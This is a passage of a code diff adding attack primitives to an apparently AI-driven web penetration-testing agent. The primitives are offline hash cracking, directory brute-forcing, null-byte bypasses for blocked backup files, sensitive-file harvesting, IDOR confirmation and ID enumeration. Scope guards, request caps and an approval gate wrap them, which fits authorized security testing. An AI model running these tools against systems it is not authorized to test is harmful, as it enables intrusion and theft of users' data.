+                                 "target": map_url, "tags": ["source-map", "info-disclosure"],
+                                 "description": ("A JavaScript source map exposes original source, revealing internal "
+                                                 "routes, API endpoints, feature flags and possible secrets."),
+                                 "evidence": ev})
+                for s in analysed["secrets"]:
+                    s = dict(s); s["confidence"] = "lead"; s["target"] = map_url
+                    findings.append(s)
+                break
+        if not analysed:
+            return ToolResult("sourcemap", url, True, "No source map found", [])
+        return ToolResult("sourcemap", url, True,
+                          f"source map analysed: {len(analysed['routes'])} routes, "
+                          f"{len(analysed['endpoints'])} endpoints, {len(analysed['secrets'])} secret lead(s)",
+                          findings)
+
+    async def _run_metadata(self, inp: dict) -> ToolResult:
+        """ACTIVE: fetch an in-scope file and extract embedded metadata (exiftool or native)."""
+        import httpx
+        import tempfile
+        import upload_tool  # native metadata fallback lives here
+        url = (inp.get("url") or "").strip()
+        if not self.scope.validate(url)[0]:
+            return ToolResult("metadata", url, False, "Off-scope", [])
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        try:
+            async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers, timeout=25) as c:
+                r = await c.get(url)
+                data = r.content[:8_000_000]
+        except Exception as e:
+            return ToolResult("metadata", url, False, f"fetch failed: {e}", [])
+        meta, tool_used = {}, "native"
+        if shutil.which("exiftool"):
+            with tempfile.NamedTemporaryFile(delete=False, suffix=os.path.splitext(url.split("?")[0])[-1]) as tf:
+                tf.write(data); tmp = tf.name
+            out, _ = await self._cmd(["exiftool", "-j", "-n", tmp], timeout=30)
+            try:
+                os.unlink(tmp)
+            except OSError:
+                pass
+            try:
+                arr = json.loads(out or "[]")
+                meta = arr[0] if arr else {}
+                tool_used = "exiftool"
+            except Exception:
+                meta = {}
+        if not meta:
+            meta = upload_tool.extract_metadata(data)  # native XMP/PDF/EXIF-ASCII fallback
+        interesting = {k: v for k, v in (meta or {}).items()
+                       if any(h in k.lower() for h in ("gps", "location", "author", "creator", "artist",
+                                                       "owner", "software", "make", "model", "email", "coord"))}
+        if not interesting:
+            return ToolResult("metadata", url, True, f"No sensitive metadata ({tool_used})", [])
+        ev = "\n".join(f"{k}: {v}" for k, v in list(interesting.items())[:25])
+        sev = "medium" if any("gps" in k.lower() or "location" in k.lower() or "coord" in k.lower()
+                              for k in interesting) else "low"
+        lead = {"title": "Sensitive metadata in served file", "severity": sev, "family": "exposure",
+                "confidence": "lead", "target": url, "tags": ["metadata", "info-disclosure", tool_used],
+                "description": ("A downloadable file embeds metadata (GPS location, author, device, or software), "
+                                "which can deanonymize users or leak internal details."),
+                "evidence": ev}
+        return ToolResult("metadata", url, True, f"metadata extracted ({tool_used})", [lead])
+
+    async def _run_hash_crack(self, inp: dict) -> ToolResult:
+        """INTRUSIVE (offline): dictionary-crack a SUPPLIED hash with hashcat/John against a
+        LOCAL wordlist. Offline analysis of a hash already held — never contacts a live auth
+        endpoint, never brute-forces credentials over the network."""
+        import tempfile
+        import wordlists as wl
+        import hashid_tool as hid
+        h = (inp.get("hash") or "").strip()
+        if not h or " " in h or len(h) > 4096:
+            return ToolResult("hash_crack", "", False, "No valid single hash supplied", [])
+        cands = hid.identify(h)
+        # resolve wordlist: catalog id -> temp file, or an absolute path
+        wlspec = inp.get("wordlist") or "passwords-common"
+        wl_path = None
+        if os.path.isabs(wlspec) and os.path.isfile(wlspec):
+            wl_path = wlspec
+        else:
+            words = wl.get_words(wlspec) or wl.get_words("passwords-common")
+            with tempfile.NamedTemporaryFile("w", delete=False, suffix=".txt") as tf:
+                tf.write("\n".join(words)); wl_path = tf.name
+        with tempfile.NamedTemporaryFile("w", delete=False, suffix=".hash") as hf:
+            hf.write(h); hash_file = hf.name
+        cracked, engine = "", ""
+        try:
+            if shutil.which("hashcat") and cands and cands[0].get("hashcat") is not None:
+                cmd = hid.hashcat_cmd(hash_file, wl_path, cands[0]["hashcat"])
+                await self._cmd(cmd, timeout=120)
+                out, _ = await self._cmd(cmd + ["--show"], timeout=30)
+                if out and ":" in out:
+                    cracked = out.strip().splitlines()[-1].split(":", 1)[-1]; engine = "hashcat"
+            elif shutil.which("john"):
+                fmt = cands[0].get("john") if cands else None
+                await self._cmd(hid.john_cmd(hash_file, wl_path, fmt), timeout=120)
+                out, _ = await self._cmd(["john", "--show"] + (["--format=" + fmt] if fmt else []) + [hash_file], timeout=30)
+                if out and ":" in out:
+                    cracked = out.strip().splitlines()[0].split(":", 1)[-1]; engine = "john"
+            else:
+                return ToolResult("hash_crack", "", True,
+                                  "Skipped — neither hashcat nor john installed (optional; offline-only feature)", [])
+        finally:
+            for p in (wl_path, hash_file):
+                try:
+                    if p and not (os.path.isabs(wlspec) and p == wlspec):
+                        os.unlink(p)
+                except OSError:
+                    pass
+        if not cracked:
+            return ToolResult("hash_crack", "", True, f"Not cracked with {wlspec} (offline dictionary)", [])
+        finding = {"title": "Weak password hash cracked offline", "severity": "high", "family": "crypto",
+                   "confidence": "confirmed", "target": "", "tags": ["hash", "offline-crack", engine],
+                   "description": ("A password hash (obtained during the assessment) was reversed offline with a "
+                                   "dictionary attack, proving weak/unsalted hashing and a guessable password."),
+                   "evidence": f"{engine} recovered the plaintext for the supplied {cands[0]['name'] if cands else 'hash'} (redacted).",
+                   "reproduction_steps": ["Load the extracted hash into hashcat/John offline",
+                                          "Run a wordlist attack (no network / no live auth)",
+                                          "Recover the plaintext"]}
+        return ToolResult("hash_crack", "", True, f"hash cracked offline ({engine})", [finding])
+
+    async def _bin_discovery(self, tool: str, cmd: list, url: str) -> ToolResult:
+        """Shared driver for optional content-discovery binaries (ferox/dirsearch/gobuster).
+        Scope-guarded, arg-array (no shell), graceful skip when the binary is absent."""
+        if not self.scope.validate(url)[0]:
+            return ToolResult(tool, url, False, "Off-scope", [])
+        out, err = await self._cmd(cmd, timeout=300)
+        if err.startswith("__MISSING__"):
+            return ToolResult(tool, url, False, "", [], f"{cmd[0]} not installed (native content_discovery + ffuf remain available)")
+        paths = sorted(set(re.findall(r"https?://[^\s\"']+", out or "")))[:400]
+        in_scope = [p for p in paths if self.scope.validate(p)[0]]
+        self._add_urls(in_scope)
+        leads = []
+        if in_scope:
+            leads.append({"title": f"Content discovered via {cmd[0]} ({len(in_scope)} path(s))",
+                          "severity": "info", "family": "recon", "confidence": "lead", "target": url,
+                          "tags": ["content-discovery", cmd[0]],
+                          "description": f"{cmd[0]} enumerated in-scope paths (verify each before reporting).",
+                          "evidence": "\n".join(in_scope[:60])})
+        return ToolResult(tool, url, True, f"{cmd[0]}: {len(in_scope)} in-scope path(s)", leads)
+
+    async def _run_ferox(self, inp: dict) -> ToolResult:
+        url = (inp.get("url") or "").strip()
+        wl = inp.get("wordlist") or "/usr/share/seclists/Discovery/Web-Content/common.txt"
+        return await self._bin_discovery("ferox", ["feroxbuster", "-u", url, "-w", wl,
+                                                   "--silent", "--no-recursion", "-k"], url)
+
+    async def _run_dirsearch(self, inp: dict) -> ToolResult:
+        url = (inp.get("url") or "").strip()
+        cmd = ["dirsearch", "-u", url, "-q", "--format=plain"]
+        if inp.get("wordlist"):
+            cmd += ["-w", inp["wordlist"]]
+        return await self._bin_discovery("dirsearch", cmd, url)
+
+    async def _run_gobuster(self, inp: dict) -> ToolResult:
+        url = (inp.get("url") or "").strip()
+        wl = inp.get("wordlist") or "/usr/share/seclists/Discovery/Web-Content/common.txt"
+        return await self._bin_discovery("gobuster", ["gobuster", "dir", "-u", url, "-w", wl,
+                                                      "-q", "--no-color", "-k"], url)
+
+    async def _run_nosqlmap(self, inp: dict) -> ToolResult:
+        """Optional NoSQLMap adapter; native run_nosqli remains the default engine."""
+        url = (inp.get("url") or "").strip()
+        if not self.scope.validate(url)[0]:
+            return ToolResult("nosqlmap", url, False, "Off-scope", [])
+        out, err = await self._cmd(["nosqlmap", "--url", url], timeout=300)
+        if err.startswith("__MISSING__"):
+            return ToolResult("nosqlmap", url, False, "", [], "nosqlmap not installed (native run_nosqli remains available)")
+        hit = bool(re.search(r"injectable|vulnerable|payload", out or "", re.I))
+        leads = []
+        if hit:
+            leads.append({"title": "NoSQL injection signal (NoSQLMap)", "severity": "medium",
+                          "family": "nosqli", "confidence": "lead", "target": url, "tags": ["nosqli", "nosqlmap"],
+                          "description": "NoSQLMap reported a NoSQL-injection signal (verify with native run_nosqli).",
+                          "evidence": (out or "")[:800]})
+        return ToolResult("nosqlmap", url, True, "nosqlmap completed", leads)
+
+    async def _run_dir_harvest(self, inp: dict) -> ToolResult:
+        """INTRUSIVE: find browsable file directories (ftp/uploads/backup/…) and harvest
+        sensitive files; on a blocked backup file, try a poison-null-byte extension bypass.
+        Scope-guarded, bounded, confirmed only when content is genuinely sensitive."""
+        import httpx
+        import exposure_tool as exp
+        base = inp.get("base_url") or inp.get("url") or ""
+        m = re.match(r"(https?://[^/]+)", base)
+        if not m:
+            return ToolResult("dir_harvest", base, False, "No base URL", [])
+        origin = m.group(1)
+        if not self.scope.validate(origin)[0]:
+            return ToolResult("dir_harvest", origin, False, "Off-scope", [])
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, harvested = [], 0
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers, timeout=20) as c:
+            async def get(u):
+                if not self.scope.validate(u)[0]:
+                    return None
+                try:
+                    return await c.get(u)
+                except Exception:
+                    return None
+            for d in exp.DIR_CANDIDATES[:20]:
+                if harvested >= 60:
+                    break
+                r = await get(origin + "/" + d)
+                if r is None or r.status_code != 200 or not exp.looks_like_listing(r.text):
+                    continue
+                for fp in exp.parse_listing(r.text):
+                    if harvested >= 60:
+                        break
+                    if not exp.is_harvestable(fp):
+                        continue
+                    furl = origin + "/" + fp.lstrip("/")
+                    fr = await get(furl)
+                    if fr is None:
+                        continue
+                    if fr.status_code == 200 and exp._SENSITIVE_SIG.search(fr.text or ""):
+                        harvested += 1
+                        findings.append(self._attach_poc(exp.harvest_finding(furl, fp, False, fr.text), furl, fr))
+                    elif fr.status_code in (401, 403):
+                        for nb in exp.nullbyte_variants(fp):
+                            nbr = await get(origin + "/" + nb.lstrip("/"))
+                            if nbr is not None and nbr.status_code == 200 and (nbr.text or "").strip():
+                                harvested += 1
+                                findings.append(self._attach_poc(
+                                    exp.harvest_finding(origin + "/" + nb.lstrip("/"), fp, True, nbr.text),
+                                    origin + "/" + nb.lstrip("/"), nbr))
+                                break
+        if harvested:
+            self.state.add_capability(self._Capability.ARBITRARY_FILE_READ, f"harvested {harvested} exposed file(s)")
+        return ToolResult("dir_harvest", origin, True, f"harvested {harvested} sensitive file(s)", findings)
+
+    # ── LLM investigative action primitives (2026-07) ────────────
+    # These hand the ReAct loop the ATOMS of manual testing — craft/modify/send a scoped
+    # request, and diff two responses — so the model can run discover→hypothesize→test→
+    # compare→adapt→confirm instead of only firing canned scanners. Every call is
+    # scope-guarded here (defence in depth on top of the wrapper), the response is
+    # size-capped and secret-redacted before the model sees it, and permission classes
+    # do the rest: http_read is ACTIVE (safe methods, ungated); http_request is INTRUSIVE
+    # (any method/body, rides the HITL gate). The model still cannot store a finding
+    # without evidence — confirmation is a deterministic diff, never the model's opinion.
+    _SAFE_METHODS = ("GET", "HEAD", "OPTIONS")
+    _RESP_CAP = 4000
+
+    def _shape_response(self, r, elapsed: float) -> dict:
+        """Model-visible response view: status, safe headers, capped+redacted body."""
+        import poc as _poc
+        hdrs = {}
+        for k, v in (r.headers.items() if r is not None else []):
+            if k.lower() in ("set-cookie", "authorization", "proxy-authorization"):
+                hdrs[k] = "<redacted>"
+            else:
+                hdrs[k] = v[:300]
+        body = (r.text if r is not None else "")[: self._RESP_CAP]
+        try:
+            body = _poc.redact(body) if hasattr(_poc, "redact") else body
+        except Exception:
+            pass
+        return {"status": r.status_code if r is not None else 0,
+                "length": len(r.text) if r is not None else 0,
+                "elapsed_ms": int(elapsed * 1000),
+                "headers": hdrs, "body": body,
+                "truncated": bool(r is not None and len(r.text) > self._RESP_CAP)}
+
+    async def _http_send(self, method: str, url: str, headers: dict, body, follow: bool):
+        import time
+        import httpx
+        if not self.budget.charge():
+            raise RuntimeError("mission request budget exhausted (%d requests)" % self.budget.limit)
+        h = {"User-Agent": _UA, **(self.session_headers or {}), **(headers or {})}
+        t0 = time.perf_counter()
+        async with httpx.AsyncClient(verify=False, follow_redirects=follow, headers=h, timeout=20) as c:
+            content = None
+            if body is not None:
+                content = body if isinstance(body, (bytes, str)) else json.dumps(body)
+            r = await c.request(method, url, content=content if isinstance(content, (bytes, str)) else None)
+            self._harvest_response(url, r)
+            try:
+                self.capture.add(method, url, r.status_code, req_headers=h, resp_headers=dict(r.headers),
+                                 resp_len=len(r.content), ms=(time.perf_counter() - t0) * 1000, engine="http",
+                                 resp_ct=r.headers.get("content-type", ""))
+            except Exception:
+                pass
+            return r, time.perf_counter() - t0
+
+    def _harvest_body(self, source: str, headers, body) -> None:
+        """Route a fetched body into the target-intel store by content-type. Shared by the
+        investigative transport (_http_send) AND the deterministic fetch helper (_http), so a
+        plain deterministic scan fills the intel store too. Best-effort; never raises."""
+        try:
+            try:
+                ct = (headers.get("content-type") or "").lower()
+            except Exception:
+                ct = ""
+            body = (body or "")[:200000]
+            u = (source or "").split("?")[0]
+            material = {"source": source, "headers": headers}
+            if "json" in ct:
+                material["json"] = body
+            elif "javascript" in ct or "ecmascript" in ct or u.endswith(".js"):
+                material["js"] = body
+            elif "text/css" in ct or u.endswith(".css"):
+                material["css"] = body
+            elif "html" in ct or u.endswith((".html", ".htm")) or (not ct and "<" in body[:200]):
+                material["html"] = body          # structured HTML mining: forms/params, links, comments, redirects
+            else:
+                material["text"] = body
+            self._intel_mod.harvest(material, self.intel)
+        except Exception:
+            pass
+
+    def _harvest_response(self, url: str, r) -> None:
+        """Harvest an httpx Response (investigative-transport path)."""
+        try:
+            self._harvest_body(url, r.headers, r.text)
+        except Exception:
+            pass
+        # cloud fingerprint: identify AWS/Azure/GCP/Cloudflare from this response + record cloud assets
+        # into the LIVE graph, so cloud is a real recon signal (not a report decoration).
+        try:
+            import cloud_intel as _ci
+            from urllib.parse import urlparse as _up
+            verdict = _ci.analyze(url=url, headers=dict(r.headers))
+            if verdict.get("is_cloud"):
+                _ci.to_graph_facts(self.graph, _up(url).netloc, verdict)
+        except Exception:
+            pass
+
+    def _resolve_headers(self, inp: dict) -> dict:
+        """Merge explicit headers with a named acquired session (inp['session'] → role).
+        The session's real token is injected here and NEVER returned to the model."""
+        h = dict(inp.get("headers") or {})
+        role = inp.get("session")
+        if role and role in self._sessions:
+            h = {**self._sessions[role], **h}
+        return h
+
+    async def _acquire_session(self, inp: dict) -> ToolResult:
+        """ACTIVE: authenticate ONCE with a supplied credential and store the session under a
+        role name for reuse (pass session=<role> to the investigative primitives). This is
+        authorized authentication with a single credential pair the agent already holds — NOT
+        credential brute-force: it is hard-capped per mission and never iterates a password
+        list. The token is stored server-side and is never exposed to the model."""
+        import httpx
+        url = (inp.get("login_url") or inp.get("url") or "").strip()
+        user = inp.get("username") or inp.get("email") or ""
+        pw = inp.get("password") or ""
+        role = inp.get("role") or "default"
+        self._login_attempts += 1
+        if self._login_attempts > 8:
+            return ToolResult("acquire_session", url, False, "", [],
+                              "login attempt cap reached (anti-brute-force): acquire_session does not iterate credentials")
+        if not url or not self.scope.validate(url)[0]:
+            return ToolResult("acquire_session", url, False, "", [], "SCOPE BLOCK: off-scope login URL")
+        auth_header, identity = None, None
+        # 1) JSON API login (SPA / REST)
+        try:
+            async with httpx.AsyncClient(verify=False, follow_redirects=True, timeout=15,
+                                         headers={"User-Agent": _UA}) as c:
+                for body in ({"email": user, "password": pw}, {"username": user, "password": pw}):
+                    try:
+                        r = await c.post(url, json=body)
+                    except Exception:
+                        continue
+                    if r.status_code in (200, 201):
+                        try:
+                            j = r.json()
+                        except Exception:
+                            j = {}
+                        tok = ((j.get("authentication") or {}).get("token") or j.get("token")
+                               or j.get("access_token") or j.get("jwt") or j.get("id_token"))
+                        if tok:
+                            auth_header = {"Authorization": "Bearer " + tok}
+                            identity = (j.get("authentication") or {}).get("umail") or user
+                            break
+                        ck = "; ".join(f"{k}={v}" for k, v in c.cookies.items())
+                        if ck:
+                            auth_header = {"Cookie": ck}; identity = user; break
+        except Exception:
+            pass
+        # 2) fallback: form login
+        if not auth_header:
+            import auth
+            res = await auth.login(url, user, pw)
+            if res.get("headers"):
+                auth_header, identity = res["headers"], user
+        if not auth_header:
+            return ToolResult("acquire_session", url, True,
+                              json.dumps({"acquired": False, "role": role, "note": "login did not yield a session"}), [])
+        self._sessions[role] = auth_header
+        kind = "bearer" if "Authorization" in auth_header else "cookie"
+        self.state.add_identity(role, {"auth_type": kind, "identity": identity,
+                                       "is_admin": bool(identity and "admin" in str(identity).lower())})
+        return ToolResult("acquire_session", url, True,
+                          json.dumps({"acquired": True, "role": role, "auth_type": kind, "identity": identity,
+                                      "usage": f'pass session="{role}" to http_read / http_diff / confirm_idor / enumerate_ids'}),
+                          [])
+
+    async def _http_read(self, inp: dict) -> ToolResult:
+        """ACTIVE: send a scope-guarded SAFE-method request (GET/HEAD/OPTIONS) with custom
+        headers (e.g. an Authorization token) and return the response to the model. The
+        read atom of investigation — IDOR/BOLA reads, JWT-accept checks, enumeration."""
+        method = (inp.get("method") or "GET").upper()
+        url = (inp.get("url") or "").strip()
+        if method not in self._SAFE_METHODS:
+            return ToolResult("http_read", url, False, "", [],
+                              f"http_read is read-only ({'/'.join(self._SAFE_METHODS)}); use http_request for {method}")
+        if not self.scope.validate(url)[0]:
+            return ToolResult("http_read", url, False, "", [], "SCOPE BLOCK: off-scope URL")
+        try:
+            r, el = await self._http_send(method, url, self._resolve_headers(inp), None, bool(inp.get("follow", True)))
+        except Exception as e:
+            return ToolResult("http_read", url, False, "", [], f"request failed: {e}")
+        view = self._shape_response(r, el)
+        return ToolResult("http_read", url, True,
+                          json.dumps({"method": method, "url": url, **view}), [])
+
+    async def _http_request(self, inp: dict) -> ToolResult:
+        """INTRUSIVE: send a scope-guarded request with ANY method + body (state-changing).
+        Rides the HITL gate (INTRUSIVE). The write atom of investigation — object
+        manipulation, forged-token POSTs, business-rule violations. Confirmation is still
+        a deterministic diff, not this call's say-so."""
+        method = (inp.get("method") or "POST").upper()
+        url = (inp.get("url") or "").strip()
+        if not self.scope.validate(url)[0]:
+            return ToolResult("http_request", url, False, "", [], "SCOPE BLOCK: off-scope URL")
+        try:
+            r, el = await self._http_send(method, url, self._resolve_headers(inp),
+                                          inp.get("body"), bool(inp.get("follow", True)))
+        except Exception as e:
+            return ToolResult("http_request", url, False, "", [], f"request failed: {e}")
+        view = self._shape_response(r, el)
+        return ToolResult("http_request", url, True,
+                          json.dumps({"method": method, "url": url, **view}), [])
+
+    async def _http_diff(self, inp: dict) -> ToolResult:
+        """ACTIVE: send two SAFE-method requests and return a DETERMINISTIC differential —
+        the confirmation-oracle substrate. status match, length delta, and body similarity
+        let the model (and truth-first checks) decide vulnerable vs safe vs inconclusive
+        without guessing. E.g. IDOR: request self-object vs other-object and compare."""
+        import difflib
+        a, b = inp.get("a") or {}, inp.get("b") or {}
+        for spec in (a, b):
+            if (spec.get("method") or "GET").upper() not in self._SAFE_METHODS:
+                return ToolResult("http_diff", "", False, "", [], "http_diff is read-only; use http_request for writes")
+            if not self.scope.validate((spec.get("url") or "").strip())[0]:
+                return ToolResult("http_diff", spec.get("url", ""), False, "", [], "SCOPE BLOCK: off-scope URL")
+        try:
+            ra, _ = await self._http_send("GET", a["url"], self._resolve_headers(a), None, True)
+            rb, _ = await self._http_send("GET", b["url"], self._resolve_headers(b), None, True)
+        except Exception as e:
+            return ToolResult("http_diff", "", False, "", [], f"request failed: {e}")
+        sim = difflib.SequenceMatcher(None, ra.text[:8000], rb.text[:8000]).ratio()
+        out = {"a": {"url": a["url"], "status": ra.status_code, "length": len(ra.text)},
+               "b": {"url": b["url"], "status": rb.status_code, "length": len(rb.text)},
+               "same_status": ra.status_code == rb.status_code,
+               "length_delta": abs(len(ra.text) - len(rb.text)),
+               "body_similarity": round(sim, 3),
+               # interpretation aid (still deterministic): two 200s with distinct bodies
+               # on an object endpoint is the IDOR signature; the model confirms with context.
+               "distinct_objects": ra.status_code == 200 and rb.status_code == 200 and sim < 0.98}
+        return ToolResult("http_diff", a.get("url", ""), True, json.dumps(out), [])
+
+    def _role_headers(self, inp: dict, prefix: str) -> dict:
+        """Resolve headers for a named role: {prefix}_session (from acquire_session) merged
+        with {prefix}_headers. Used to test an object across TWO identities."""
+        h = dict(inp.get(prefix + "_headers") or {})
+        role = inp.get(prefix + "_session")
+        if role and role in self._sessions:
+            h = {**self._sessions[role], **h}
+        return h
+
+    async def _confirm_idor(self, inp: dict) -> ToolResult:
+        """ACTIVE oracle-helper for IDOR/BOLA. Ownership is only proven with TWO identities:
+        the OWNER (who legitimately holds the object) and the ATTACKER (a different identity).
+        A CONFIRMED finding is produced only when the attacker reads the SAME object the owner
+        sees (high response similarity, both 200) — that is genuine cross-user access. With
+        only ONE identity the tool cannot prove ownership, so it emits a LEAD, never a
+        confirmed finding (this is the fix for over-confirming on two distinct 200s)."""
+        import difflib
+        target = (inp.get("target_url") or "").strip()
+        if not target:
+            return ToolResult("confirm_idor", "", False, "", [], "target_url required")
+        if not self.scope.validate(target)[0]:
+            return ToolResult("confirm_idor", target, False, "", [], "SCOPE BLOCK: off-scope URL")
+        owner_h = self._role_headers(inp, "owner")
+        attacker_h = self._role_headers(inp, "attacker")
+
+        # ── strong path: two distinct identities ──
+        if owner_h and attacker_h:
+            try:
+                ro, _ = await self._http_send("GET", target, owner_h, None, True)
+                ra, _ = await self._http_send("GET", target, attacker_h, None, True)
+            except Exception as e:
+                return ToolResult("confirm_idor", target, False, "", [], f"request failed: {e}")
+            sim = difflib.SequenceMatcher(None, ro.text[:8000], ra.text[:8000]).ratio()
+            confirmed = (ro.status_code == 200 and ra.status_code == 200 and len(ra.text) > 2 and sim >= 0.9)
+            detail = {"mode": "two-identity", "confirmed": confirmed, "owner_status": ro.status_code,
+                      "attacker_status": ra.status_code, "owner_attacker_similarity": round(sim, 3)}
+            if not confirmed:
+                return ToolResult("confirm_idor", target, True, json.dumps(detail), [])
+            f = {"title": "IDOR / BOLA — cross-user object access confirmed", "severity": "high",
+                 "target": target, "family": "idor", "cwe": "CWE-639", "confidence": "confirmed",
+                 "tags": ["idor", "bola", "access-control"],
+                 "description": ("An object owned by one user was read by a DIFFERENT authenticated user. The object "
+                                 "identifier is not authorization-checked, so any user can read another user's records."),
+                 "impact": "Read other users' data (PII, orders, baskets); bulk exfiltration by walking the id space.",
+                 "reproduction_steps": [f"As the owner, GET {target} → 200 (owner's object)",
+                                        f"As a DIFFERENT user, GET {target} → 200 with the SAME object "
+                                        f"(response similarity {round(sim, 3)}) — cross-user read"],
+                 "evidence": (f"owner GET {target} -> {ro.status_code} ({len(ro.text)}b)\n"
+                              f"attacker (different identity) GET {target} -> {ra.status_code} ({len(ra.text)}b); "
+                              f"owner/attacker similarity {round(sim, 3)} (>=0.9 = same object)")}
+            self.state.add_capability(self._Capability.FOREIGN_OBJECT_READ, f"cross-user read of {target}")
+            self.state.add_object(target, owner_role="owner", status=200)
+            return ToolResult("confirm_idor", target, True, json.dumps(detail), [f])
+
+        # ── weak path: one identity → LEAD only (cannot prove ownership) ──
+        owned = (inp.get("owned_url") or "").strip()
+        headers = self._resolve_headers(inp) or owner_h or attacker_h
+        if not owned:
+            return ToolResult("confirm_idor", target, True,
+                              json.dumps({"mode": "single-identity", "confirmed": False,
+                                          "note": "provide owner_session + attacker_session to CONFIRM cross-user "
+                                                  "access; with owned_url only, a single-identity heuristic emits a lead"}),
+                              [])
+        control = re.sub(r"/(\d+)(\D*)$", lambda m: "/99999999" + (m.group(2) or ""), target)
+        try:
+            ro, _ = await self._http_send("GET", owned, headers, None, True)
+            rt, _ = await self._http_send("GET", target, headers, None, True)
+            rc, _ = (await self._http_send("GET", control, headers, None, True)) if control != target else (rt, 0)
+        except Exception as e:
+            return ToolResult("confirm_idor", target, False, "", [], f"request failed: {e}")
+        sim_ot = difflib.SequenceMatcher(None, ro.text[:8000], rt.text[:8000]).ratio()
+        sim_tc = difflib.SequenceMatcher(None, rt.text[:8000], rc.text[:8000]).ratio()
+        signal = (rt.status_code == 200 and ro.status_code == 200 and len(rt.text) > 2
+                  and sim_ot < 0.98 and (rc.status_code >= 400 or sim_tc < 0.95))
+        detail = {"mode": "single-identity", "confirmed": False, "idor_signal": signal,
+                  "owned_status": ro.status_code, "target_status": rt.status_code,
+                  "owned_target_similarity": round(sim_ot, 3)}
+        leads = []
+        if signal:
+            leads.append({"title": "Possible IDOR/BOLA — object id not access-checked (single-identity signal)",
+                          "severity": "medium", "target": target, "family": "idor", "confidence": "lead",
+                          "cwe": "CWE-639", "tags": ["idor", "bola", "access-control"],
+                          "description": ("One session read two distinct objects by changing the id. This is an IDOR "
+                                          "SIGNAL, not proof of ownership — CONFIRM by reading the target as a DIFFERENT "
+                                          "user (owner_session + attacker_session)."),
+                          "evidence": f"owned {owned} -> {ro.status_code}; target {target} -> {rt.status_code}; "
+                                      f"similarity {round(sim_ot, 3)}; control {control} -> "
+                                      f"{rc.status_code if control != target else 'n/a'}"})
+        return ToolResult("confirm_idor", target, True, json.dumps(detail), leads)
+
+    async def _run_enumerate_ids(self, inp: dict) -> ToolResult:
+        """INTRUSIVE: bounded object-id enumeration on a templated URL — the IDOR-at-scale
+        primitive. DECLARATIVE recipe only (no code from the model): a url containing {id}, a
+        numeric range (hard-capped), optional session headers. Returns the ids whose response
+        is a distinct populated 200 (vs a nonexistent-id baseline). Emits a LEAD, not a
+        confirmed finding — use confirm_idor to prove ownership. Scope-guarded per request."""
+        import difflib
+        tmpl = (inp.get("url_template") or inp.get("url") or "").strip()
+        headers = self._resolve_headers(inp)
+        if "{id}" not in tmpl:
+            return ToolResult("enumerate_ids", tmpl, False, "", [], "url_template must contain {id}")
+        if not self.scope.validate(tmpl.replace("{id}", "1"))[0]:
+            return ToolResult("enumerate_ids", tmpl, False, "", [], "SCOPE BLOCK: off-scope URL")
+        lo = max(0, int(inp.get("start", 1)))
+        hi = min(int(inp.get("end", lo + 20)), lo + 50)   # hard request cap
+        try:
+            rbase, _ = await self._http_send("GET", tmpl.replace("{id}", "99999999"), headers, None, True)
+        except Exception:
+            rbase = None
+        accessible = []
+        for i in range(lo, hi + 1):
+            u = tmpl.replace("{id}", str(i))
+            if not self.scope.validate(u)[0]:
+                continue
+            try:
+                r, _ = await self._http_send("GET", u, headers, None, True)
+            except Exception:
+                continue
+            if r.status_code == 200 and len(r.text) > 2:
+                distinct = (rbase is None or r.status_code != rbase.status_code
+                            or difflib.SequenceMatcher(None, r.text[:4000], (rbase.text[:4000] if rbase else "")).ratio() < 0.95)
+                if distinct:
+                    accessible.append(i)
+        out = {"template": tmpl, "range": [lo, hi], "accessible_ids": accessible[:100], "count": len(accessible)}
+        leads = []
+        if len(accessible) >= 2:
+            leads.append({"title": f"Enumerable objects by id ({len(accessible)} in {lo}..{hi})", "severity": "medium",
+                          "target": tmpl, "family": "idor", "confidence": "lead",
+                          "tags": ["idor", "enumeration", "bola"],
+                          "description": ("Sequential object ids return distinct populated records. If these belong to "
+                                          "other users this is a bulk IDOR — confirm ownership with confirm_idor."),
+                          "evidence": f"accessible ids: {accessible[:30]}"})
+        return ToolResult("enumerate_ids", tmpl, True, json.dumps(out), leads)
+
+    async def _enumerate_ids(self, inp: dict) -> ToolResult:
+        """Top-level dispatch alias. The CLAUDE_TOOLS spec is named `enumerate_ids`, so execute()'s
+        getattr(self, "_" + name) resolves here; inside logic playbooks the same verb is mapped
+        explicitly (workflow.py) to _run_enumerate_ids. Without this the model could call the
+        advertised enumerate_ids tool top-level and get 'Unknown tool' — a broken IDOR-at-scale path."""
+        return await self._run_enumerate_ids(inp)
+
+    async def _run_authz_matrix(self, inp: dict) -> ToolResult:
+        """ACTIVE: the two-user AUTHORIZATION MATRIX. Replays each discovered operation as every
+        persona (anonymous, user_a, user_b, [privileged]) through the scoped + captured transport,
+        then reads the DIFFERENCES deterministically:
+          - missing_authentication : anon got the same protected data an authed role did
+          - bfla (vertical)        : a normal user reached a privileged-looking function
+          - bola_idor (horizontal) : user_b read the SAME protected object user_a holds while the
+            ANONYMOUS control is denied — the anon-denied control proves the object is owned/
+            protected, so two different users reading identical bytes is confirmed cross-user access.
+        A genuinely PUBLIC endpoint (anon + A + B all see it) yields NO finding. Read-only (GET);
+        write/vertical state-change proofs are separate bounded oracles. Roles are referenced by
+        NAME — the raw session token is resolved server-side from the session store, never passed in
+        or shown to the model."""
+        import difflib
+        import authz as _authz
+        import authz_matrix as _am
+        base = (inp.get("base_url") or "").strip()
+        roles = inp.get("roles") or []            # [{role, rank, tenant}] — NO secrets here
+        operations = inp.get("operations") or []  # [{request, path}]
+        pair = inp.get("pair")                    # (owner_role, attacker_role) for horizontal read
+        if not roles or not operations:
+            return ToolResult("authz_matrix", base, True,
+                              json.dumps({"ran": False, "note": "need >=1 role and >=1 operation"}), [])
+        anon_role = next((r["role"] for r in roles if r.get("rank", 1) == 0), None)
+
+        def _headers_for(role, rank):
+            return {} if rank == 0 else dict(self._sessions.get(role, {}))
+
+        # REAL transport counters (CHAD re-audit #2): PROVE authenticated requests actually happened
+        # per persona, instead of inferring matrix_ops*personas. attempted = a request that carried
+        # this role's real session; succeeded = the server accepted + served it (2xx/3xx). status_dist
+        # + endpoints_touched are durable evidence the requests hit the wire and passed the auth layer.
+        tc = {"attempted": 0, "succeeded": 0, "with_auth_material": 0, "by_role": {},
+              "status_dist": {}, "_endpoints": set()}
+
+        async def _fetch(path, role, rank):
+            url = path if path.startswith("http") else base.rstrip("/") + "/" + path.lstrip("/")
+            if not self.scope.validate(url)[0]:
